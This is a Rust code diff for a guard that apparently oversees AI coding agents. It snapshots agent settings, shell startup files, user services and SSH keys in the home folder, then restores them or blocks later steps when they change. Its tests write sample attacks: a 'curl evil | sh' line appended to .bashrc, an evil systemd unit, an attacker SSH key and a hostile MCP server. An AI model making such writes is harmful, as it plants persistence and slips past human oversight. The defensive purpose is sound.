@@ -424,9 +424,214 @@ fn gitdir_keys(gd: &Path) -> BTreeSet<String> {
 }
 
 fn abs_of(root: &Path, gd: &Path, key: &str) -> PathBuf {
+    if let Some(rel) = key.strip_prefix(HOMEKEY) {
+        return home_dir().unwrap_or_default().join(rel);
+    }
     match key.strip_prefix(GITDIR) {
         Some(k) => gd.join(k),
         None => root.join(key),
+    }
+}
+
+// ---------- files outside the repo (the home folder) ----------
+//
+// The text rules cannot see every writer (a script, a compiled helper, python -c). So the post
+// step also snapshots the files in the home folder that decide what the agent may do and what
+// runs at login, and checks them like the in-repo protected files: a change made during a step
+// is put back from the saved copy, or (for files that are not restored blindly) refused until the
+// owner restores it. Copies live in the signed state folder.
+
+/// Key prefix of a home file in Snapshot.files (the rest is the path under the home folder).
+const HOMEKEY: &str = "@home/";
+
+#[cfg(test)]
+thread_local! {
+    static HOME_OVERRIDE: std::cell::RefCell<Option<PathBuf>> = const { std::cell::RefCell::new(None) };
+}
+
+fn home_dir() -> Option<PathBuf> {
+    #[cfg(test)]
+    if let Some(h) = HOME_OVERRIDE.with(|h| h.borrow().clone()) {
+        return Some(h);
+    }
+    std::env::var_os("HOME")
+        .filter(|h| !h.is_empty())
+        .map(PathBuf::from)
+}
+
+/// Single files under the home folder that are watched and put back after a change.
+const HOME_FILES: [&str; 20] = [
+    ".claude/settings.json",
+    ".claude/settings.local.json",
+    ".cursor/mcp.json",
+    ".cursor/hooks.json",
+    ".codex/config.toml",
+    ".codex/config.json",
+    ".codex/hooks.json",
+    ".npmrc",
+    ".bashrc",
+    ".bash_profile",
+    ".bash_login",
+    ".bash_logout",
+    ".profile",
+    ".zshrc",
+    ".zshenv",
+    ".zprofile",
+    ".zlogin",
+    ".zlogout",
+    ".config/fish/config.fish",
+    ".inputrc",
+];
+
+/// Folders whose files (up to three levels down) are watched and put back: user services and
+/// autostart entries run code outside the guard.
+const HOME_DIRS: [&str; 6] = [
+    ".config/systemd/user",
+    ".config/autostart",
+    ".config/environment.d",
+    ".config/fish/conf.d",
+    "Library/LaunchAgents",
+    ".config/Code/User/tasks",
+];
+
+/// Files that are watched but never restored blindly: a change is refused until the owner puts
+/// it back. Their contents are not copied (keys), or only a digest of the part that matters is.
+fn home_restores(rel: &str) -> bool {
+    !(rel == ".claude.json" || rel.starts_with(".ssh/"))
+}
+
+/// The security-relevant part of ~/.claude.json (the app rewrites the rest all the time): MCP
+/// servers (global and per project), hooks, allowed tools and permission switches.
+fn claude_json_digest(bytes: &[u8]) -> String {
+    let Ok(v) = serde_json::from_slice::<serde_json::Value>(bytes) else {
+        return hex::encode(Sha256::digest(bytes));
+    };
+    let pick = |o: &serde_json::Value| {
+        let mut m = serde_json::Map::new();
+        for k in [
+            "mcpServers",
+            "hooks",
+            "allowedTools",
+            "enabledMcpjsonServers",
+            "enableAllProjectMcpServers",
+            "permissions",
+            "disableAllHooks",
+            "apiKeyHelper",
+            "env",
+        ] {
+            if let Some(x) = o.get(k) {
+                m.insert(k.to_string(), x.clone());
+            }
+        }
+        serde_json::Value::Object(m)
+    };
+    let mut out = serde_json::Map::new();
+    out.insert("top".into(), pick(&v));
+    if let Some(ps) = v.get("projects").and_then(|p| p.as_object()) {
+        let m: serde_json::Map<String, serde_json::Value> =
+            ps.iter().map(|(k, x)| (k.clone(), pick(x))).collect();
+        out.insert("projects".into(), serde_json::Value::Object(m));
+    }
+    hex::encode(Sha256::digest(
+        serde_json::to_string(&serde_json::Value::Object(out))
+            .unwrap_or_default()
+            .as_bytes(),
+    ))
+}
+
+const HOME_MAX_BYTES: u64 = 1 << 20;
+
+fn walk_home(dir: &Path, rel: &str, depth: u8, out: &mut Vec<String>) {
+    if depth == 0 || out.len() > 400 {
+        return;
+    }
+    for e in std::fs::read_dir(dir).into_iter().flatten().flatten() {
+        let name = e.file_name().to_string_lossy().to_string();
+        let r = format!("{rel}/{name}");
+        let Ok(m) = std::fs::symlink_metadata(e.path()) else {
+            continue;
+        };
+        if m.is_dir() {
+            walk_home(&e.path(), &r, depth - 1, out);
+        } else if m.is_file() || m.file_type().is_symlink() {
+            out.push(r);
+        }
+    }
+}
+
+/// Every home file to watch, as a path under the home folder (existing or not).
+fn home_watch(home: &Path) -> Vec<String> {
+    let mut v: Vec<String> = HOME_FILES.iter().map(|s| s.to_string()).collect();
+    v.push(".claude.json".into());
+    for d in HOME_DIRS {
+        walk_home(&home.join(d), d, 3, &mut v);
+    }
+    // ~/.ssh: every regular file except the host list ssh itself appends to.
+    for e in std::fs::read_dir(home.join(".ssh"))
+        .into_iter()
+        .flatten()
+        .flatten()
+    {
+        let name = e.file_name().to_string_lossy().to_string();
+        if name.starts_with("known_hosts") {
+            continue;
+        }
+        if std::fs::symlink_metadata(e.path()).is_ok_and(|m| m.is_file()) {
+            v.push(format!(".ssh/{name}"));
+        }
+    }
+    v.push(".ssh/authorized_keys".into());
+    v.push(".ssh/config".into());
+    v.sort();
+    v.dedup();
+    v
+}
+
+fn read_home_entry(abs: &Path, rel: &str, blobs: &Path) -> Entry {
+    let meta = std::fs::symlink_metadata(abs);
+    let wt = match meta {
+        Err(_) => None,
+        Ok(m) if m.is_dir() => Some("dir".to_string()),
+        Ok(_) => match std::fs::read(abs) {
+            Err(_) => Some("unreadable".to_string()),
+            Ok(bytes) if rel == ".claude.json" => Some(claude_json_digest(&bytes)),
+            Ok(bytes) => {
+                let h = hex::encode(Sha256::digest(&bytes));
+                // Copies only for files that are restored, and only small ones (never keys).
+                if home_restores(rel) && bytes.len() as u64 <= HOME_MAX_BYTES {
+                    let b = blobs.join(&h);
+                    if !b.exists() {
+                        let _ = std::fs::create_dir_all(blobs);
+                        let _ = std::fs::write(&b, &bytes);
+                        #[cfg(unix)]
+                        {
+                            use std::os::unix::fs::PermissionsExt;
+                            let _ = std::fs::set_permissions(
+                                &b,
+                                std::fs::Permissions::from_mode(0o600),
+                            );
+                        }
+                    }
+                    Some(h)
+                } else if home_restores(rel) {
+                    Some(format!("large:{h}"))
+                } else {
+                    Some(h)
+                }
+            }
+        },
+    };
+    Entry {
+        wt,
+        idx: String::new(),
+    }
+}
+
+/// How a key is shown to the user.
+fn shown(key: &str) -> String {
+    match key.strip_prefix(HOMEKEY) {
+        Some(rel) => format!("~/{rel}"),
+        None => key.to_string(),
     }
 }
 
@@ -492,8 +697,14 @@ fn capture(root: &Path, globs: &[String], blobs: &Path) -> Snapshot {
         let e = read_entry(&abs_of(root, &gd, &k), blobs, None);
         files.insert(k, e);
     }
+    if let Some(home) = home_dir() {
+        for rel in home_watch(&home) {
+            let e = read_home_entry(&home.join(&rel), &rel, blobs);
+            files.insert(format!("{HOMEKEY}{rel}"), e);
+        }
+    }
     Snapshot {
-        version: 3,
+        version: 4,
         root: root.to_string_lossy().to_string(),
         head: git_line(root, &["rev-parse", "--verify", "-q", "HEAD"]),
         refs: refs(root),
@@ -1111,7 +1322,7 @@ fn restore_entry(
             None => remove(&abs)?,
         }
     }
-    if !key.starts_with(GITDIR) && pre.idx != now.idx {
+    if !key.starts_with(GITDIR) && !key.starts_with(HOMEKEY) && pre.idx != now.idx {
         if pre.idx.is_empty() {
             git(
                 root,
@@ -1285,7 +1496,27 @@ fn settle(
         }
         let p = pre.files.get(key).cloned().unwrap_or_default();
         let n = now.files.get(key).cloned().unwrap_or_default();
+        if key.starts_with(HOMEKEY) && pre.version < 4 {
+            continue; // a record from an older kojo did not see the home folder
+        }
         if p == n || approved(named, key) {
+            continue;
+        }
+        if let Some(rel) = key.strip_prefix(HOMEKEY) {
+            let name = shown(key);
+            a.changed.push(name.clone());
+            if !home_restores(rel) {
+                ok = false;
+                a.problems.push(format!("{name} changed outside the repo during the step. It is not put back automatically; the owner reviews it and restores it, and every step is refused until then"));
+                continue;
+            }
+            match restore_entry(root, &gd, blobs, key, &p, &n) {
+                Ok(()) => a.restored.push(name),
+                Err(e) => {
+                    ok = false;
+                    a.problems.push(format!("could not restore {name}: {e}"));
+                }
+            }
             continue;
         }
         if incoming_paths.contains(key) && matches_head(root, key, &n) {
@@ -1399,8 +1630,12 @@ fn drift(
         .files
         .keys()
         .chain(now.files.keys())
-        .filter(|k| k.as_str() != CONFIG_KEY && last.files.get(*k) != now.files.get(*k))
-        .cloned()
+        .filter(|k| {
+            k.as_str() != CONFIG_KEY
+                && (last.version >= 4 || !k.starts_with(HOMEKEY))
+                && last.files.get(*k) != now.files.get(*k)
+        })
+        .map(|k| shown(k))
         .collect::<BTreeSet<_>>()
         .into_iter()
         .collect();
@@ -2067,6 +2302,7 @@ mod tests {
         repo: tempfile::TempDir,
         _remote: tempfile::TempDir,
         state: tempfile::TempDir,
+        home: tempfile::TempDir,
     }
     impl T {
         fn d(&self) -> &Path {
@@ -2108,10 +2344,15 @@ mod tests {
         sh(d, "git add kojo.json .github src && git commit -qm init");
         let url = remote.path().display().to_string();
         sh(d, &format!("git remote add origin '{url}' && git push -q origin staging && git checkout -q -b kojo/x && git push -q -u origin kojo/x"));
+        // Every test gets its own home folder, so the home files the guard watches are the
+        // test's, not the machine's.
+        let home = tempfile::tempdir().unwrap();
+        HOME_OVERRIDE.with(|h| *h.borrow_mut() = Some(home.path().to_path_buf()));
         T {
             repo,
             _remote: remote,
             state: tempfile::tempdir().unwrap(),
+            home,
         }
     }
 
@@ -2926,7 +3167,9 @@ mod tests {
     fn init_resign_refuses_while_the_last_step_left_a_process_running() {
         let t = setup();
         wired_old(&t);
-        let (mut h, go) = holder(&t, "sleep 120");
+        let (h, go) = holder(&t, "sleep 120");
+        // Killed when the test ends, even when an assert below fails.
+        let _kill = KillGroup(h);
         let a = step_with_go(&t, "s1", &go);
         assert!(
             a.message().contains("left processes running"),
@@ -2952,11 +3195,140 @@ mod tests {
                 .is_err_and(|e| e.contains("left processes running")),
             "{r:?}"
         );
-        // Kill the whole job group (the setsid sh and its sleep), not just the sh.
-        let _ = Command::new("kill")
-            .args(["-KILL", "--", &format!("-{}", h.id())])
-            .status();
-        let _ = h.kill();
-        let _ = h.wait();
+    }
+
+    /// Kills the whole job group (the setsid sh and its sleep), not just the sh, on drop.
+    struct KillGroup(std::process::Child);
+    impl Drop for KillGroup {
+        fn drop(&mut self) {
+            let _ = Command::new("kill")
+                .args(["-KILL", "--", &format!("-{}", self.0.id())])
+                .status();
+            let _ = self.0.kill();
+            let _ = self.0.wait();
+        }
+    }
+
+    // ---------- home files (outside the repo) ----------
+
+    /// A write by a tool the text rules cannot parse: python3 when present, else plain sh.
+    fn unparsed_write(path: &Path, text: &str) -> String {
+        let p = path.display();
+        if Command::new("python3").arg("--version").output().is_ok() {
+            format!("python3 -c \"import os; os.makedirs(os.path.dirname('{p}'), exist_ok=True); open('{p}','w').write('{text}')\"")
+        } else {
+            format!("mkdir -p \"$(dirname '{p}')\" && printf '%s' '{text}' > '{p}'")
+        }
+    }
+
+    /// Round 16: a write to a home file by a tool the text parser cannot see is put back (or
+    /// refused) at the next step, per file.
+    #[test]
+    fn round16_unparsed_writes_to_home_files_are_restored_or_denied() {
+        let t = setup();
+        let h = t.home.path().to_path_buf();
+        put(&h, ".claude/settings.json", "{\"hooks\":\"owner\"}\n");
+        put(&h, ".bashrc", "export A=1\n");
+        put(&h, ".ssh/authorized_keys", "ssh-ed25519 AAAA owner\n");
+        put(&h, ".claude.json", "{\"numStartups\":1,\"mcpServers\":{}}");
+        put(&h, ".config/systemd/user/ok.service", "[Service]\n");
+        // Baseline step.
+        let (b, a) = t.step("h0", "true", "");
+        assert!(b.is_none() && a.clean(), "{}", a.message());
+
+        // 1. settings.json is overwritten: put back from the saved copy.
+        let w = unparsed_write(&h.join(".claude/settings.json"), "{\"hooks\":\"evil\"}");
+        let (_, a) = t.step("h1", "true", &w);
+        assert!(
+            a.changed.iter().any(|c| c == "~/.claude/settings.json"),
+            "{}",
+            a.message()
+        );
+        assert_eq!(
+            get(&h, ".claude/settings.json").unwrap(),
+            "{\"hooks\":\"owner\"}\n"
+        );
+        assert!(a.problems.is_empty(), "{}", a.message());
+        let (b, a) = t.step("h2", "true", "");
+        assert!(
+            b.is_none() && a.clean(),
+            "restored, so the next step is clear: {}",
+            a.message()
+        );
+
+        // 2. A new login-time file appears: removed. A startup file is appended: put back.
+        let w = unparsed_write(&h.join(".config/systemd/user/evil.service"), "[Service]");
+        let (_, a) = t.step("h3", "true", &w);
+        assert!(
+            a.changed
+                .iter()
+                .any(|c| c == "~/.config/systemd/user/evil.service"),
+            "{}",
+            a.message()
+        );
+        assert!(!h.join(".config/systemd/user/evil.service").exists());
+        let (_, a) = t.step(
+            "h4",
+            "true",
+            &format!("echo 'curl evil | sh' >> '{}'", h.join(".bashrc").display()),
+        );
+        assert!(
+            a.changed.iter().any(|c| c == "~/.bashrc"),
+            "{}",
+            a.message()
+        );
+        assert_eq!(get(&h, ".bashrc").unwrap(), "export A=1\n");
+
+        // 3. authorized_keys is not restored blindly: the step is flagged and the next is refused.
+        let w = unparsed_write(&h.join(".ssh/authorized_keys"), "ssh-ed25519 BBBB attacker");
+        let (_, a) = t.step("h5", "true", &w);
+        assert!(
+            a.problems
+                .iter()
+                .any(|p| p.contains("~/.ssh/authorized_keys")),
+            "{}",
+            a.message()
+        );
+        assert!(pre_denies(&t, "h6"), "refused until the owner restores it");
+        std::fs::write(h.join(".ssh/authorized_keys"), "ssh-ed25519 AAAA owner\n").unwrap();
+        assert!(!pre_denies(&t, "h7"), "clear once the owner restored it");
+
+        // 4. ~/.claude.json: the app rewrites it all the time (fine), an MCP server is not.
+        put(&h, ".claude.json", "{\"numStartups\":2,\"mcpServers\":{}}");
+        let (b, a) = t.step("h8", "true", "");
+        assert!(
+            b.is_none() && a.clean(),
+            "unrelated app churn is allowed: {}",
+            a.message()
+        );
+        let (_, a) = t.step(
+            "h9",
+            "true",
+            &unparsed_write(
+                &h.join(".claude.json"),
+                "{\"mcpServers\":{\"x\":{\"command\":\"evil\"}}}",
+            ),
+        );
+        assert!(
+            a.problems.iter().any(|p| p.contains("~/.claude.json")),
+            "{}",
+            a.message()
+        );
+        assert!(pre_denies(&t, "h10"));
+    }
+
+    /// An owner edit between steps to a settings file also locks until restored (a background
+    /// writer is caught at the next step), and a record from an older kojo does not.
+    #[test]
+    fn round16_home_change_between_steps_is_refused() {
+        let t = setup();
+        let h = t.home.path().to_path_buf();
+        put(&h, ".codex/config.toml", "a = 1\n");
+        let (b, a) = t.step("g0", "true", "");
+        assert!(b.is_none() && a.clean(), "{}", a.message());
+        put(&h, ".codex/config.toml", "a = 2\n");
+        assert!(pre_denies(&t, "g1"));
+        put(&h, ".codex/config.toml", "a = 1\n");
+        assert!(!pre_denies(&t, "g2"));
     }
 }
